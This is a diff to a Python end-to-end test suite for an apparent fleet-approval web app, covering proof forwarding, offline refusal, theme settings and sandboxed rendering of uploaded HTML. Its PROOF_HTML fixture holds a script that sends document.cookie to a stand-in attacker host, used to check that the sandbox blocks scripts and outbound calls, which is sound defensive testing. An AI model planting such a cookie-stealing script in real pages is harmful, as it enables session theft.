@@ -18,14 +18,16 @@ from wire_target import WireConfig, WireTarget, config_from_json
 HERE = pathlib.Path(__file__).resolve().parent
 MODES = ("local", "hosted")
 BROWSERS = ("chromium", "webkit")
+VIEWPORTS: dict[str, JSON] = {"laptop": [1440, 900], "tablet": [768, 1024], "phone": [390, 844]}
 PNG_HEX = "89504e470d0a1a0a0000000d49484452" + "00" * 16
 DRAFT = "Line one with accents: caf\u00e9 na\u00efve\nline two\twith a tab\n\u6700\u5f8c\u306e\u884c"
 OFFLINE_COPY = re.compile(r"devbox-s1 offline since \d\d:\d\d\. No approval sent\.")
 PROOF_HTML = (
     "<!doctype html><html><head>"
-    '<meta http-equiv="refresh" content="0;url=https://attacker.example.test/">'
+    '<meta http-equiv="refresh" content="0;url=refreshed-by-the-proof">'
     "</head><body><h1>Proof</h1>"
-    "<script>fetch('https://attacker.example.test/steal?c=' + document.cookie)</script>"
+    "<script>window.__pwned = true; document.documentElement.setAttribute('data-pwned', 'script');"
+    "fetch('https://attacker.example.test/steal?c=' + document.cookie)</script>"
     "</body></html>"
 )
 
@@ -181,9 +183,8 @@ def quote_reply_with_image(run: StoryRun) -> None:
 def forward_proof(run: StoryRun) -> None:
     card = find_card(run.seen, vc.FLEET_MAIN, "a42")
     sha = card.proofs[0] if card is not None and card.proofs else ""
-    realm = vc.realm_of(SEAT_C)
-    before = run.do({"op": "media_get", "actor": SEAT_C, "realm": realm, "sha256": sha})
-    run.check("destination_blocked_before_forward", before.status == 403, before.status)
+    before = run.do({"op": "media_probe", "actor": SEAT_C, "sha256": sha})
+    run.check("destination_blocked_before_forward", before.status == 404, before.status)
     forward = captain(
         "chat_forward",
         card_id="$card:main:a42",
@@ -191,25 +192,25 @@ def forward_proof(run: StoryRun) -> None:
         to_seat=SEAT_C,
         client_id="story3-forward",
         note="Please review this proof.",
-        provenance={"ledgerId": "forged", "forwardedBy": SEAT_A},
+        forwardedFrom={"ledgerId": "forged", "forwardedBy": SEAT_A},
     )
     sent = run.do(forward)
     run.check("forward_accepted", sent.accepted, sent.code)
-    stamp = vc.as_dict(sent.body.get("provenance"))
+    stamp = vc.as_dict(sent.body.get("forwardedFrom"))
     origin = (stamp.get("askId"), stamp.get("machineLabel"), stamp.get("fleet"), stamp.get("sha256"))
     run.check("provenance_names_origin", origin == ("a42", vc.MACHINE_DEVBOX, vc.FLEET_MAIN, sha), stamp)
     derived = card is not None and (stamp.get("ledgerId"), stamp.get("rev")) == (card.ledger_id, card.rev)
     run.check("provenance_is_server_derived", derived and stamp.get("forwardedBy") == CAPTAIN, stamp)
     landed = [message for message in thread_messages(run.seen, SEAT_C) if message.get("id") == sent.body.get("msg_id")]
-    whole = len(landed) == 1 and landed[0].get("provenance") == stamp and landed[0].get("attachments") == [sha]
+    whole = len(landed) == 1 and landed[0].get("forwardedFrom") == stamp and landed[0].get("attachments") == [sha]
     run.check("destination_seat_receives_forward", whole, landed)
-    after = run.do({"op": "media_get", "actor": SEAT_C, "realm": realm, "sha256": sha})
+    after = run.do({"op": "media_probe", "actor": SEAT_C, "sha256": sha})
     run.check("destination_realm_granted", after.status == 200, after.status)
-    other = run.do({"op": "media_get", "actor": SEAT_B, "realm": vc.realm_of(SEAT_B), "sha256": sha})
-    run.check("unrelated_realm_still_refused", other.status == 403, other.status)
-    again = run.do({**forward, "provenance": {"askId": "a99", "forwardedBy": "nobody"}})
-    kept = [message for message in thread_messages(run.seen, SEAT_C) if message.get("provenance") is not None]
-    frozen = again.body.get("provenance") == stamp and len(kept) == 1 and kept[0].get("provenance") == stamp
+    other = run.do({"op": "media_probe", "actor": SEAT_B, "sha256": sha})
+    run.check("unrelated_realm_still_refused", other.status == 404, other.status)
+    again = run.do({**forward, "forwardedFrom": {"askId": "a99", "forwardedBy": "nobody"}})
+    kept = [message for message in thread_messages(run.seen, SEAT_C) if message.get("forwardedFrom") is not None]
+    frozen = again.body.get("forwardedFrom") == stamp and len(kept) == 1 and kept[0].get("forwardedFrom") == stamp
     run.check("provenance_immutable_on_retry", frozen, again.body)
     forged = run.do({**forward, "actor": SEAT_C, "client_id": "story3-forged"})
     run.check("seat_cannot_forge_forward", forged.status == 403, forged.status)
@@ -271,19 +272,25 @@ def offline_refusal(run: StoryRun) -> None:
     card = find_card(run.seen, vc.FLEET_MAIN, "a43")
     card_id = card.card_id if card is not None else ""
     note = "Hold until the 15:00 deploy window\nsecond line \u2713"
-    run.do(ui("open_docket", "phone", card_id=card_id, viewport=[390, 844]))
+    run.do(ui("open_docket", "phone", card_id=card_id, viewport=VIEWPORTS["phone"]))
     run.do(ui("type_draft", "phone", card_id=card_id, text=note))
+    picked = docket_of(run.do(ui("choose", "phone", card_id=card_id, option_key="A")))
+    ready = picked.get("chosen") == "A" and vc.dig(picked, "primary", "enabled") is True
+    run.check("choice_arms_primary_while_online", ready, picked)
     run.do(control("machine_link", machine_uid=vc.MACHINE_DEVBOX, state="offline"))
     run.do(control("clock_advance", seconds=11))
     docket = docket_of(run.do(ui("refresh", "phone", card_id=card_id)))
     choices = [vc.as_dict(choice) for choice in vc.as_list(docket.get("options"))]
     dead = bool(choices) and not any(choice.get("enabled") for choice in choices)
-    run.check("all_hold_actions_disabled", dead and vc.dig(docket, "primary", "enabled") is False, docket)
+    guarded = docket.get("chosen") == "A" and vc.dig(docket, "primary", "enabled") is False
+    run.check("all_hold_actions_disabled", dead and guarded, docket)
     banner = vc.as_str(docket.get("banner"))
     run.check("offline_copy_names_machine_and_no_approval", OFFLINE_COPY.fullmatch(banner) is not None, banner)
     run.check("draft_preserved_offline", docket.get("draft") == note, docket.get("draft"))
-    click = run.do(ui("choose", "phone", card_id=card_id, option_key="A"))
+    click = run.do(ui("choose", "phone", card_id=card_id, option_key="B"))
     run.check("disabled_choice_refuses_click", click.status == 409, click.status)
+    tap = run.do(ui("tap_primary", "phone", card_id=card_id, request_key="story6-tap"))
+    run.check("offline_primary_tap_refused", (tap.status, tap.code) == (409, "disabled"), tap)
     answer = captain(
         "web_answer",
         card_id=card_id,
@@ -296,10 +303,11 @@ def offline_refusal(run: StoryRun) -> None:
     run.check(
         "server_refuses_ledger_not_current", (refused.status, refused.code) == (409, "ledger_not_current"), refused
     )
-    pending = vc.as_dict(vc.dig(run.seen.get("local"), "pending"))
-    run.check("no_approval_banked", "story6-answer" not in pending, sorted(pending))
-    rank = run.do(captain("web_rank", card_id=card_id, captain_rank=2, request_key="story6-rank"))
+    ask_key = card.ask_key if card is not None else ""
+    rank = run.do(captain("web_rank", ask_key=ask_key, captain_rank=2, request_key="story6-rank"))
     run.check("rank_edit_refused_offline", (rank.status, rank.code) == (409, "ledger_not_current"), rank)
+    pending = vc.dig(run.seen.get("local"), "pending")
+    run.check("no_approval_banked", pending == {} and not decisions(run.seen), pending)
     chat = run.do(captain("chat_send", seat=SEAT_A, client_id="story6-chat", text="Chat still works"))
     run.check("chat_stays_usable", chat.accepted, chat.code)
     run.do(control("machine_link", machine_uid=vc.MACHINE_DEVBOX, state="connected"))
@@ -395,18 +403,30 @@ def ledger_merge(run: StoryRun) -> None:
     run.check("claim_conflict_isolated_to_one_ledger", fleet_state(run, vc.FLEET_MAIN) == "current")
 
 
+def theme_surface(run: StoryRun, device: str) -> dict[str, JSON]:
+    return run.do(ui("theme_controls", device, viewport=VIEWPORTS[device])).body
+
+
+def theme_only_in_settings(surface: dict[str, JSON]) -> bool:
+    return (
+        sorted(vc.strings(surface.get("settings"))) == sorted(vc.THEMES)
+        and surface.get("main_ui_toggles") == 0
+        and surface.get("views_scanned") == list(vc.MAIN_VIEWS)
+    )
+
+
 def theme_choice(run: StoryRun) -> None:
-    controls = run.do(ui("theme_controls", "laptop"))
-    only = controls.body.get("settings") == list(vc.THEMES) and controls.body.get("main_ui_toggles") == 0
-    run.check("theme_toggle_only_in_settings", only, controls.body)
+    surfaces: dict[str, JSON] = {device: theme_surface(run, device) for device in VIEWPORTS}
+    only = all(theme_only_in_settings(vc.as_dict(surface)) for surface in surfaces.values())
+    run.check("theme_toggle_only_in_settings", only, surfaces)
     saved = run.do(captain("settings_put", device="laptop", theme="dark"))
     run.check("dark_choice_saved", saved.accepted and saved.body.get("theme") == "dark", saved.body)
     phone = run.do(captain("settings_get", device="phone"))
     run.check("theme_follows_to_second_device", phone.body.get("theme") == "dark", phone.body)
     later = run.do(captain("settings_get", device="laptop-next-session"))
     run.check("theme_kept_across_sessions", later.body.get("theme") == "dark", later.body)
-    drawn = run.do(ui("theme_controls", "phone", viewport=[390, 844]))
-    run.check("second_device_renders_saved_theme", drawn.body.get("applied") == "dark", drawn.body)
+    drawn: dict[str, JSON] = {device: theme_surface(run, device).get("applied") for device in ("tablet", "phone")}
+    run.check("second_device_renders_saved_theme", drawn == {"tablet": "dark", "phone": "dark"}, drawn)
     odd = run.do(captain("settings_put", device="laptop", theme="neon"))
     run.check("unknown_theme_refused", odd.status == 400 and run.seen.get("theme") == "dark", odd.status)
     seat = run.do({"op": "settings_put", "actor": SEAT_C, "device": "laptop", "theme": "light"})
@@ -515,6 +535,8 @@ def inert_proof(run: StoryRun) -> None:
     attributes = vc.as_dict(frame.body.get("iframe"))
     bare = (attributes.get("sandbox"), attributes.get("referrerpolicy")) == ("", "no-referrer")
     run.check("iframe_sandbox_empty_no_referrer", bare, attributes)
+    shell_csp = vc.as_str(frame.body.get("shell_csp"))
+    run.check("app_shell_frames_only_self", vc.frame_sources(shell_csp) == ["'self'"], shell_csp)
     still = (frame.body.get("scripts"), frame.body.get("frame_requests")) == (0, 0)
     run.check("scripts_do_not_run_or_call_out", still, frame.body)
     run.check("effect_buttons_outside_frame", frame.body.get("effect_buttons_in_frame") == 0, frame.body)
@@ -526,8 +548,8 @@ def inert_proof(run: StoryRun) -> None:
     run.check("ungranted_blob_403", blob.status == 403, blob.status)
     span = run.do(captain("media_get", realm=elsewhere, sha256=sha, range=[0, 15]))
     run.check("ungranted_range_403", span.status == 403, span.status)
-    seat = run.do({"op": "media_get", "actor": SEAT_C, "realm": realm, "sha256": sha, "range": [0, 15]})
-    run.check("cross_realm_seat_range_403", seat.status == 403, seat.status)
+    seat = run.do({"op": "media_probe", "actor": SEAT_C, "sha256": sha})
+    run.check("ungranted_seat_probe_404", seat.status == 404, seat.status)
     part = run.do(captain("media_get", realm=realm, sha256=sha, range=[0, 15]))
     ranged = part.status == 206 and part.headers.get("content-range", "").startswith("bytes 0-15/")
     run.check("granted_range_206", ranged and part.body.get("bytes") == 16, part.headers)
@@ -623,13 +645,15 @@ STORIES: tuple[Story, ...] = (
         "Offline refusal",
         "offline-refusal",
         (
+            "choice_arms_primary_while_online",
             "all_hold_actions_disabled",
             "offline_copy_names_machine_and_no_approval",
             "draft_preserved_offline",
             "disabled_choice_refuses_click",
+            "offline_primary_tap_refused",
             "server_refuses_ledger_not_current",
-            "no_approval_banked",
             "rank_edit_refused_offline",
+            "no_approval_banked",
             "chat_stays_usable",
             "nothing_applied_after_reconnect",
             "draft_survives_reconnect",
@@ -723,12 +747,13 @@ STORIES: tuple[Story, ...] = (
             "csp_names_script_src_none_and_sandbox",
             "html_typed_with_nosniff",
             "iframe_sandbox_empty_no_referrer",
+            "app_shell_frames_only_self",
             "scripts_do_not_run_or_call_out",
             "effect_buttons_outside_frame",
             "web_crypto_digest_matches_download",
             "ungranted_blob_403",
             "ungranted_range_403",
-            "cross_realm_seat_range_403",
+            "ungranted_seat_probe_404",
             "granted_range_206",
             "absent_blob_gives_no_existence_oracle",
         ),
